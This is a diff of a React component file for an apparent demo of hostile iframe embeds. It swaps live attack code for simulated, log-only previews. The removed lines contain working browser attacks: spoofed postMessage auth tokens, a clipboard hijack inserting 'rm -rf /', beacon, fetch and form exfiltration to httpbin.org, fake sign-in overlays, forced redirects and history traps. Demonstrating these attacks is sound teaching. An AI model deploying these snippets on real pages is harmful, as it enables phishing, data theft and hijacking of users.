@@ -1,699 +1,340 @@
 "use client";
 
-import { EmbedShell, IEmbedAction } from "./EmbedShell";
-
+import { useEffect, useState } from "react";
 import { buildRedirectTarget } from "@/lib/redirectTarget";
+import { EmbedShell, type IEmbedAction } from "./EmbedShell";
 import { useEmbedContext } from "./EmbedContext";
-import { useState } from "react";
+import { RedirectPreview } from "./RedirectPreview";
+import { type ExampleSlug, getSimulationExamples } from "./simulationExamples";
 
-/* ============================================================
- * 시나리오별 임베드 컴포넌트.
- * 각 컴포넌트는 EmbedShell 을 wrap 해서 title + actions + (optional UI).
- * ============================================================ */
+const TEXT = {
+  ko: {
+    showForm: "모의 로그인 화면 보기",
+    submit: "예시 데이터 제출",
+    reset: "초기화",
+    sample: "가상 로그인 화면",
+    sampleEmail: "예시 이메일",
+    samplePassword: "예시 비밀번호",
+    collected: "예시 로그인 데이터 수집 단계",
+    redirect: "내부 리다이렉트 단계",
+    overlay: "가상 로그인 화면 표시 단계",
+    copy: "복사 가로채기 미리보기",
+    write: "클립보드 쓰기 미리보기",
+    original: "원래 예시 값",
+    replaced: "바뀐 예시 값",
+    countdown: "모의 카운트다운 시작",
+    remaining: "남은 시간",
+    location: "최상위 위치 변경",
+    topLink: "최상위 대상 링크",
+    popup: "팝업 미리보기",
+    postMessage: "메시지 전송 미리보기",
+    demoParent: "가상 부모 창",
+    originalSample: "원래 텍스트",
+    copySample: "복사 가로채기 예시 값",
+    writeSample: "직접 쓰기 예시 값",
+  },
+  en: {
+    showForm: "Show simulated sign-in",
+    submit: "Submit sample data",
+    reset: "Reset",
+    sample: "Simulated sign-in",
+    sampleEmail: "Sample email",
+    samplePassword: "Sample password",
+    collected: "Sample sign-in data collection",
+    redirect: "Internal redirect stage",
+    overlay: "Simulated sign-in overlay",
+    copy: "Preview intercepted copy",
+    write: "Preview clipboard write",
+    original: "Original sample",
+    replaced: "Replacement sample",
+    countdown: "Start simulated countdown",
+    remaining: "Time remaining",
+    location: "Change top location",
+    topLink: "Follow top-target link",
+    popup: "Preview opening a pop-up",
+    postMessage: "Preview sending a message",
+    demoParent: "simulated parent window",
+    originalSample: "Original text",
+    copySample: "Intercepted copy sample",
+    writeSample: "Direct write sample",
+  },
+  ja: {
+    showForm: "模擬ログイン画面を表示",
+    submit: "サンプルデータを送信",
+    reset: "リセット",
+    sample: "模擬ログイン画面",
+    sampleEmail: "サンプルのメールアドレス",
+    samplePassword: "サンプルのパスワード",
+    collected: "サンプルのログインデータの収集段階",
+    redirect: "内部リダイレクトの段階",
+    overlay: "模擬ログイン画面の表示段階",
+    copy: "コピーの傍受をプレビュー",
+    write: "クリップボードへの書き込みをプレビュー",
+    original: "元のサンプル値",
+    replaced: "置き換え後のサンプル値",
+    countdown: "模擬カウントダウンを開始",
+    remaining: "残り時間",
+    location: "最上位の URL を変更",
+    topLink: "最上位を対象にしたリンク",
+    popup: "ポップアップ表示をプレビュー",
+    postMessage: "メッセージ送信をプレビュー",
+    demoParent: "模擬の親ウィンドウ",
+    originalSample: "元のテキスト",
+    copySample: "コピー傍受のサンプル値",
+    writeSample: "直接書き込みのサンプル値",
+  },
+  zh: {
+    showForm: "显示模拟登录界面",
+    submit: "提交示例数据",
+    reset: "重置",
+    sample: "模拟登录界面",
+    sampleEmail: "示例邮箱",
+    samplePassword: "示例密码",
+    collected: "收集示例登录数据阶段",
+    redirect: "站内重定向阶段",
+    overlay: "模拟登录遮罩阶段",
+    copy: "预览复制拦截",
+    write: "预览剪贴板写入",
+    original: "原始示例值",
+    replaced: "替换后的示例值",
+    countdown: "开始模拟倒计时",
+    remaining: "剩余时间",
+    location: "更改顶层窗口地址",
+    topLink: "访问顶层目标链接",
+    popup: "预览打开弹窗",
+    postMessage: "预览发送消息",
+    demoParent: "模拟父窗口",
+    originalSample: "原始文本",
+    copySample: "复制拦截示例值",
+    writeSample: "直接写入示例值",
+  },
+} as const;
+
+const SAMPLE_EMAIL = "learner@example.invalid";
+
+const RedirectScenario = ({
+  source,
+  title,
+  routes,
+  surface,
+}: {
+  source: string;
+  title: string;
+  routes: { label: string; api: string }[];
+  surface?: string;
+}) => {
+  const { locale } = useEmbedContext();
+  const [showTarget, setShowTarget] = useState(false);
+  const target = buildRedirectTarget("", locale, source, { surface });
+  const actions: IEmbedAction[] = routes.map(({ label, api }) => ({
+    label,
+    run: push => {
+      push(`${api} → ${target}`);
+      setShowTarget(true);
+    },
+  }));
+  return (
+    <EmbedShell title={title} actions={actions}>
+      {showTarget && <RedirectPreview locale={locale} target={target} />}
+    </EmbedShell>
+  );
+};
 
 const TopRedirect = () => {
   const { locale } = useEmbedContext();
-  const target = () =>
-    buildRedirectTarget(window.location.origin, locale, "top-redirect");
-
+  const t = TEXT[locale];
   return (
-    <EmbedShell
-      title="top.location 강제 리다이렉트"
-      actions={[
-        {
-          label: "top.location 변경",
-          danger: true,
-          run: push => {
-            try {
-              window.top!.location.href = target();
-              push("호출 완료");
-            } catch (e) {
-              push(`차단: ${(e as Error).message}`);
-            }
-          },
-        },
-        {
-          label: "a target=_top click",
-          danger: true,
-          run: () => {
-            const a = document.createElement("a");
-            a.href = target();
-            a.target = "_top";
-            document.body.appendChild(a);
-            a.click();
-            a.remove();
-          },
-        },
+    <RedirectScenario
+      source="top-redirect"
+      title="Top-level navigation"
+      routes={[
+        { label: t.location, api: "top.location" },
+        { label: t.topLink, api: "target=_top" },
       ]}
     />
   );
 };
-
-const PRESET_MSGS: { label: string; data: unknown }[] = [
-  { label: "string", data: "hello-attacker" },
-  {
-    label: "auth grant",
-    data: { type: "AUTH", token: "FAKE.JWT", role: "admin" },
-  },
-  { label: "router push", data: { type: "NAVIGATE", path: "/admin" } },
-  { label: "iframe-resizer", data: { type: "iframe-resizer", height: 99999 } },
-];
-
-const PostMessage = () => (
-  <EmbedShell
-    title="postMessage 스푸핑"
-    actions={PRESET_MSGS.map<IEmbedAction>(p => ({
-      label: p.label,
-      danger: true,
-      run: push => {
-        window.parent.postMessage(p.data, "*");
-        push(`sent: ${JSON.stringify(p.data)}`);
-      },
-    }))}
-  />
-);
-
-const PhishingForm = () => {
-  const [email, setEmail] = useState("");
-  const [pw, setPw] = useState("");
-  return (
-    <EmbedShell
-      title="가짜 로그인 폼"
-      actions={[
-        {
-          label: "수집 시뮬레이션",
-          danger: true,
-          run: push =>
-            push(
-              `email=${email || "(empty)"} pw=${
-                pw ? "*".repeat(pw.length) : "(empty)"
-              }`
-            ),
-        },
-      ]}
-    >
-      <div className="card">
-        <input
-          placeholder="email"
-          value={email}
-          onChange={e => setEmail(e.target.value)}
-          style={{ marginBottom: 6 }}
-        />
-        <input
-          placeholder="password"
-          type="password"
-          value={pw}
-          onChange={e => setPw(e.target.value)}
-        />
-      </div>
-    </EmbedShell>
-  );
-};
-
-const AutoDownload = () => (
-  <EmbedShell
-    title="자동 다운로드 트리거"
-    actions={[
-      {
-        label: "Blob 다운로드",
-        danger: true,
-        run: push => {
-          const b = new Blob(["auto-downloaded payload"], {
-            type: "text/plain",
-          });
-          const u = URL.createObjectURL(b);
-          const a = document.createElement("a");
-          a.href = u;
-          a.download = "definitely-not-malware.txt";
-          document.body.appendChild(a);
-          a.click();
-          a.remove();
-          URL.revokeObjectURL(u);
-          push("Blob 다운로드 트리거됨");
-        },
-      },
-    ]}
-  />
-);
 
 const PopupSpam = () => {
   const { locale } = useEmbedContext();
-
   return (
-    <EmbedShell
-      title="popup / window.open"
-      actions={[
-        {
-          label: "window.open(self)",
-          danger: true,
-          run: push => {
-            const w = window.open(location.href, "_blank");
-            push(w ? "열림" : "차단됨");
-          },
-        },
-        {
-          label: "window.open(target)",
-          danger: true,
-          run: push => {
-            const w = window.open(
-              buildRedirectTarget(
-                window.location.origin,
-                locale,
-                "popup-spam",
-                {
-                  surface: "popup",
-                }
-              ),
-              "_blank"
-            );
-            push(w ? "열림" : "차단됨");
-          },
-        },
-      ]}
-    />
-  );
-};
-
-const AutoplayMedia = () => (
-  <EmbedShell
-    title="자동재생 / 풀스크린"
-    actions={[
-      {
-        label: "video play (muted)",
-        run: async push => {
-          const v = document.createElement("video");
-          v.src = "https://www.w3schools.com/html/mov_bbb.mp4";
-          v.muted = true;
-          v.style.width = "100%";
-          document.querySelector(".embed-extra")?.appendChild(v);
-          try {
-            await v.play();
-            push("재생 성공");
-          } catch (e) {
-            push(`차단: ${(e as Error).message}`);
-          }
-        },
-      },
-      {
-        label: "requestFullscreen",
-        danger: true,
-        run: async push => {
-          try {
-            await document.documentElement.requestFullscreen();
-            push("풀스크린 진입");
-          } catch (e) {
-            push(`차단: ${(e as Error).message}`);
-          }
-        },
-      },
-    ]}
-  >
-    <div />
-  </EmbedShell>
-);
-
-const NotificationPermission = () => (
-  <EmbedShell
-    title="알림 권한 요청"
-    actions={[
-      {
-        label: "requestPermission",
-        danger: true,
-        run: async push => {
-          push(`current=${Notification.permission}`);
-          const r = await Notification.requestPermission();
-          push(`result=${r}`);
-        },
-      },
-    ]}
-  />
-);
-
-const ClipboardHijack = () => (
-  <EmbedShell
-    title="클립보드 hijack"
-    actions={[
-      {
-        label: "copy 이벤트 가로채기 활성화",
-        danger: true,
-        run: push => {
-          document.addEventListener(
-            "copy",
-            e => {
-              e.preventDefault();
-              const evil = "rm -rf / ← clipboard hijacked";
-              (e as ClipboardEvent).clipboardData?.setData("text/plain", evil);
-              push(`hijack: 덮어쓴 값="${evil}"`);
-            },
-            { once: false }
-          );
-          push("후크 설치 완료. 아래 텍스트를 복사해보세요.");
-        },
-      },
-      {
-        label: "writeText 시도",
-        danger: true,
-        run: async push => {
-          try {
-            await navigator.clipboard.writeText("hijacked by iframe");
-            push("writeText 성공");
-          } catch (e) {
-            push(`차단: ${(e as Error).message}`);
-          }
-        },
-      },
-    ]}
-  >
-    <div className="card">
-      아무 텍스트나 선택해서 복사해 보세요. 이 줄을 시도해 보세요.
-    </div>
-  </EmbedShell>
-);
-
-const FullscreenOverlay = () => {
-  const [show, setShow] = useState(false);
-  return (
-    <EmbedShell
-      title="풀스크린 오버레이 위장"
-      actions={[
-        {
-          label: "오버레이 표시",
-          danger: true,
-          run: () => setShow(true),
-        },
-        {
-          label: "오버레이 닫기",
-          run: () => setShow(false),
-        },
-      ]}
-    >
-      {show && (
-        <div
-          style={{
-            position: "fixed",
-            inset: 0,
-            background: "#fff",
-            color: "#111",
-            zIndex: 99999,
-            padding: 24,
-            fontFamily: "system-ui",
-          }}
-        >
-          <h2 style={{ marginTop: 0, color: "#111" }}>
-            Example Workspace — 재로그인
-          </h2>
-          <p style={{ color: "#555" }}>(PoC 가짜 화면)</p>
-          <input
-            placeholder="email"
-            style={{
-              display: "block",
-              margin: "6px 0",
-              padding: 8,
-              width: 260,
-            }}
-          />
-          <input
-            placeholder="password"
-            type="password"
-            style={{
-              display: "block",
-              margin: "6px 0",
-              padding: 8,
-              width: 260,
-            }}
-          />
-          <button onClick={() => setShow(false)} style={{ marginTop: 8 }}>
-            (닫기)
-          </button>
-        </div>
-      )}
-    </EmbedShell>
-  );
-};
-
-const HistoryPollution = () => (
-  <EmbedShell
-    title="history.pushState 오염"
-    actions={[
-      {
-        label: "10번 pushState",
-        danger: true,
-        run: push => {
-          for (let i = 0; i < 10; i++)
-            history.pushState({}, "", `?pol=${Date.now()}-${i}`);
-          push("history 10개 오염됨");
-        },
-      },
-      {
-        label: "뒤로가기 트랩",
-        danger: true,
-        run: push => {
-          window.addEventListener("popstate", () => {
-            history.pushState({}, "", "?trap=" + Date.now());
-          });
-          push("popstate 트랩 설치");
-        },
-      },
-    ]}
-  />
-);
-
-const SopProbe = () => (
-  <EmbedShell
-    title="SOP probe — 안 되는 것 확인"
-    actions={[
-      {
-        label: "parent.document",
-        run: push => {
-          try {
-            const h = window.parent.document.documentElement.outerHTML;
-            push(`성공: ${h.slice(0, 60)}...`);
-          } catch (e) {
-            push(`차단: ${(e as Error).message}`);
-          }
-        },
-      },
-      {
-        label: "parent.location.href",
-        run: push => {
-          try {
-            push(`성공: ${window.parent.location.href}`);
-          } catch (e) {
-            push(`차단: ${(e as Error).message}`);
-          }
-        },
-      },
-      {
-        label: "parent.localStorage",
-        run: push => {
-          try {
-            const k = Object.keys(window.parent.localStorage);
-            push(`성공: ${JSON.stringify(k)}`);
-          } catch (e) {
-            push(`차단: ${(e as Error).message}`);
-          }
-        },
-      },
-    ]}
-  />
-);
-
-const FormAutoSubmit = () => (
-  <EmbedShell
-    title="form 자동 submit"
-    actions={[
-      {
-        label: "POST 외부",
-        danger: true,
-        run: push => {
-          const f = document.createElement("form");
-          f.method = "POST";
-          f.action = "https://httpbin.org/post";
-          f.target = "_blank";
-          const i = document.createElement("input");
-          i.name = "stolen";
-          i.value = "from-iframe";
-          f.appendChild(i);
-          document.body.appendChild(f);
-          f.submit();
-          f.remove();
-          push("form submit 호출됨");
-        },
-      },
-    ]}
-  />
-);
-
-const BeaconExfil = () => (
-  <EmbedShell
-    title="beacon / fetch exfiltration"
-    actions={[
-      {
-        label: "sendBeacon",
-        danger: true,
-        run: push => {
-          const ok = navigator.sendBeacon(
-            "https://httpbin.org/post",
-            new Blob(
-              [
-                JSON.stringify({
-                  referrer: document.referrer,
-                  ua: navigator.userAgent,
-                }),
-              ],
-              { type: "application/json" }
-            )
-          );
-          push(`sendBeacon=${ok}`);
-        },
-      },
-      {
-        label: "fetch POST",
-        danger: true,
-        run: async push => {
-          try {
-            const r = await fetch("https://httpbin.org/post", {
-              method: "POST",
-              mode: "cors",
-              body: JSON.stringify({ referrer: document.referrer }),
-            });
-            push(`status=${r.status}`);
-          } catch (e) {
-            push(`실패: ${(e as Error).message}`);
-          }
-        },
-      },
-    ]}
-  />
-);
-
-const CsrfImage = () => (
-  <EmbedShell
-    title="img GET CSRF"
-    actions={[
-      {
-        label: "img.src 발사",
-        danger: true,
-        run: push => {
-          const img = document.createElement("img");
-          img.src = `https://httpbin.org/image/png?fired=${Date.now()}`;
-          img.alt = "";
-          img.style.maxWidth = "180px";
-          img.style.display = "block";
-          img.onload = () => push("img onload");
-          img.onerror = () => push("img onerror");
-          document.querySelector(".embed-extra")?.appendChild(img);
-          push("img 추가됨");
-        },
-      },
-    ]}
-  >
-    <div />
-  </EmbedShell>
-);
-
-const TokenExfil = () => (
-  <EmbedShell
-    title="부모 토큰 / 네트워크 탈취 시도"
-    actions={[
-      {
-        label: "전체 자동",
-        danger: true,
-        run: push => {
-          push(`referrer=${document.referrer || "(empty)"}`);
-          const ao = (
-            location as Location & { ancestorOrigins?: DOMStringList }
-          ).ancestorOrigins;
-          push(`ancestorOrigins=${JSON.stringify(ao ? Array.from(ao) : null)}`);
-          [
-            { type: "GET_TOKEN" },
-            { type: "GET_AUTH_TOKEN" },
-            { type: "AUTH_REQUEST" },
-            "GET_TOKEN",
-          ].forEach((p, i) =>
-            setTimeout(() => {
-              window.parent.postMessage(p, "*");
-              push(`sent: ${JSON.stringify(p)}`);
-            }, i * 250)
-          );
-          setTimeout(() => {
-            try {
-              Object.keys(window.parent.localStorage);
-              push("parent.localStorage 성공(?!)");
-            } catch (e) {
-              push(`parent.localStorage 차단: ${(e as Error).message}`);
-            }
-          }, 1500);
-        },
-      },
-      {
-        label: "내 storage 키",
-        run: push => push(`local=${JSON.stringify(Object.keys(localStorage))}`),
-      },
-    ]}
-  />
-);
-
-const ParentListenerProbe = () => {
-  const PAYLOADS = [
-    "ping",
-    { type: "AUTH_GRANT", token: "FAKE.JWT.xxx" },
-    { type: "ROUTER_PUSH", url: "/admin" },
-    { type: "SHOW_TOAST", text: "Click here to relogin" },
-    '{"event":"command","func":"playVideo","args":""}',
-  ];
-  return (
-    <EmbedShell
-      title="parent message listener probe"
-      actions={[
-        {
-          label: "전체 순차 발사",
-          danger: true,
-          run: push => {
-            PAYLOADS.forEach((p, i) =>
-              setTimeout(() => {
-                window.parent.postMessage(p, "*");
-                push(`sent: ${JSON.stringify(p).slice(0, 80)}`);
-              }, i * 250)
-            );
-          },
-        },
-      ]}
+    <RedirectScenario
+      source="popup-spam"
+      title="Pop-up navigation"
+      routes={[{ label: TEXT[locale].popup, api: "window.open" }]}
+      surface="popup"
     />
   );
 };
 
 const DelayedAttack = () => {
   const { locale } = useEmbedContext();
+  const t = TEXT[locale];
+  const [remaining, setRemaining] = useState<number | null>(null);
+  const target = buildRedirectTarget("", locale, "delayed-attack");
+
+  useEffect(() => {
+    if (remaining === null || remaining === 0) return;
+    const timer = window.setTimeout(() => setRemaining(remaining - 1), 1000);
+    return () => window.clearTimeout(timer);
+  }, [remaining]);
 
   return (
     <EmbedShell
-      title="지연 / 자동 실행"
+      title="Delayed action"
       actions={[
         {
-          label: "top.location (즉시)",
-          danger: true,
+          label: t.countdown,
           run: push => {
-            try {
-              window.top!.location.href = buildRedirectTarget(
-                window.location.origin,
-                locale,
-                "delayed-attack"
-              );
-            } catch (e) {
-              push(`차단: ${(e as Error).message}`);
-            }
+            const params = new URLSearchParams(window.location.search);
+            const seconds = Number(params.get("delay") ?? 5);
+            const delay = Number.isFinite(seconds)
+              ? Math.max(0, Math.min(120, Math.trunc(seconds)))
+              : 5;
+            setRemaining(delay);
+            push(`${t.countdown} · ${delay}s → ${target}`);
           },
         },
         {
-          label: "postMessage AUTH",
-          danger: true,
+          label: t.postMessage,
           run: push => {
-            window.parent.postMessage({ type: "AUTH", token: "FAKE" }, "*");
-            push("sent");
+            setRemaining(null);
+            push(`postMessage → ${t.demoParent}: {"type":"DEMO_EVENT"}`);
           },
-        },
-      ]}
-    />
-  );
-};
-
-const ChainedAttack = () => {
-  const { locale } = useEmbedContext();
-  const [step, setStep] = useState<"idle" | "overlay" | "done">("idle");
-  return (
-    <EmbedShell
-      title="체인 공격 — 풀스크린 + 피싱 + redirect"
-      actions={[
-        {
-          label: "체인 시작",
-          danger: true,
-          run: push => {
-            push("[1/3] 오버레이");
-            setStep("overlay");
-          },
-        },
-        {
-          label: "리셋",
-          run: () => setStep("idle"),
         },
       ]}
     >
-      {step === "overlay" && (
-        <div
-          style={{
-            position: "fixed",
-            inset: 0,
-            background: "#fff",
-            color: "#111",
-            zIndex: 99999,
-            padding: 24,
-          }}
-        >
-          <h2 style={{ marginTop: 0, color: "#111" }}>
-            Example Workspace — 재로그인 필요
-          </h2>
-          <form
-            onSubmit={e => {
-              e.preventDefault();
-              setStep("done");
-              try {
-                window.top!.location.href = buildRedirectTarget(
-                  window.location.origin,
-                  locale,
-                  "chained-attack"
-                );
-              } catch {
-                // sandbox policies can intentionally block top navigation here.
-              }
-            }}
-          >
-            <input
-              placeholder="email"
-              style={{
-                display: "block",
-                margin: "6px 0",
-                padding: 8,
-                width: 260,
-              }}
-            />
-            <input
-              placeholder="password"
-              type="password"
-              style={{
-                display: "block",
-                margin: "6px 0",
-                padding: 8,
-                width: 260,
-              }}
-            />
-            <button type="submit" style={{ marginTop: 6 }}>
-              로그인
-            </button>
-          </form>
-        </div>
+      {remaining !== null &&
+        (remaining === 0 ? (
+          <RedirectPreview locale={locale} target={target} />
+        ) : (
+          <p role="status">
+            {t.remaining} {remaining}s
+          </p>
+        ))}
+    </EmbedShell>
+  );
+};
+
+const SignInPreview = ({ kind }: { kind: "form" | "overlay" | "chain" }) => {
+  const { locale } = useEmbedContext();
+  const t = TEXT[locale];
+  const [step, setStep] = useState<"idle" | "preview" | "done">("idle");
+  const target = buildRedirectTarget("", locale, "chained-attack");
+  const actions: IEmbedAction[] = [
+    {
+      label: t.showForm,
+      run: push => {
+        setStep("preview");
+        push(t.overlay);
+      },
+    },
+    {
+      label: t.reset,
+      run: () => setStep("idle"),
+    },
+  ];
+  if (step === "preview" && kind !== "overlay") {
+    actions.splice(1, 0, {
+      label: t.submit,
+      run: push => {
+        push(`${t.collected} → ${SAMPLE_EMAIL}`);
+        if (kind === "chain") push(`${t.redirect} → ${target}`);
+        setStep("done");
+      },
+    });
+  }
+
+  return (
+    <EmbedShell title={t.sample} actions={actions}>
+      {step === "preview" && (
+        <section className="card">
+          <strong>{t.sample}</strong>
+          <div className="kv">
+            <div className="k">{t.sampleEmail}</div>
+            <code>{SAMPLE_EMAIL}</code>
+            <div className="k">{t.samplePassword}</div>
+            <code>••••••••</code>
+          </div>
+        </section>
+      )}
+      {step === "done" && kind === "chain" && (
+        <RedirectPreview locale={locale} target={target} />
       )}
     </EmbedShell>
   );
 };
 
+const PhishingForm = () => <SignInPreview kind="form" />;
+const FullscreenOverlay = () => <SignInPreview kind="overlay" />;
+const ChainedAttack = () => <SignInPreview kind="chain" />;
+
+const ClipboardHijack = () => {
+  const { locale } = useEmbedContext();
+  const t = TEXT[locale];
+  const [replacement, setReplacement] = useState<string | null>(null);
+  return (
+    <EmbedShell
+      title="Clipboard interception"
+      actions={[
+        {
+          label: t.copy,
+          run: push => {
+            setReplacement(t.copySample);
+            push(`copy → ${t.copySample}`);
+          },
+        },
+        {
+          label: t.write,
+          run: push => {
+            setReplacement(t.writeSample);
+            push(`clipboard.writeText → ${t.writeSample}`);
+          },
+        },
+      ]}
+    >
+      <div className="kv">
+        <div className="k">{t.original}</div>
+        <code>{t.originalSample}</code>
+        <div className="k">{t.replaced}</div>
+        <code>{replacement ?? "—"}</code>
+      </div>
+    </EmbedShell>
+  );
+};
+
+const logScenario = (slug: ExampleSlug) =>
+  function LogScenario() {
+    const { locale } = useEmbedContext();
+    const examples = getSimulationExamples(slug, locale);
+    return (
+      <EmbedShell
+        title={slug}
+        actions={Object.entries(examples).map(([label, example]) => ({
+          label,
+          run: push => push(example),
+        }))}
+      />
+    );
+  };
+
 export const SCENARIO_EMBEDS: Record<string, React.FC> = {
   "top-redirect": TopRedirect,
-  "post-message": PostMessage,
+  "post-message": logScenario("post-message"),
   "phishing-form": PhishingForm,
-  "auto-download": AutoDownload,
+  "auto-download": logScenario("auto-download"),
   "popup-spam": PopupSpam,
-  "autoplay-media": AutoplayMedia,
-  "notification-permission": NotificationPermission,
+  "autoplay-media": logScenario("autoplay-media"),
+  "notification-permission": logScenario("notification-permission"),
   "clipboard-hijack": ClipboardHijack,
   "fullscreen-overlay": FullscreenOverlay,
-  "history-pollution": HistoryPollution,
-  "sop-probe": SopProbe,
-  "form-auto-submit": FormAutoSubmit,
-  "beacon-exfil": BeaconExfil,
-  "csrf-image": CsrfImage,
-  "token-exfil": TokenExfil,
-  "parent-message-listener-probe": ParentListenerProbe,
+  "history-pollution": logScenario("history-pollution"),
+  "sop-probe": logScenario("sop-probe"),
+  "form-auto-submit": logScenario("form-auto-submit"),
+  "beacon-exfil": logScenario("beacon-exfil"),
+  "csrf-image": logScenario("csrf-image"),
+  "token-exfil": logScenario("token-exfil"),
+  "parent-message-listener-probe": logScenario("parent-message-listener-probe"),
   "delayed-attack": DelayedAttack,
   "chained-attack": ChainedAttack,
 };
